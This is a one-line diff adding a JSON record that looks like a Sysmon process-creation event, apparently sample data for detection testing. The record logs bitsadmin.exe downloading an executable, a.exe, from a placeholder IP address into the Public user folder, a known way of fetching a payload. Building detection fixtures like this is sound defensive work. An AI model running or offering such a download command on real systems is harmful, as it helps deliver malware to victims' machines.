@@ -1,0 +1,1 @@
+{"EventID": 1, "Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin.exe /transfer job1 http://203.0.113.50/a.exe C:\\Users\\Public\\a.exe"}
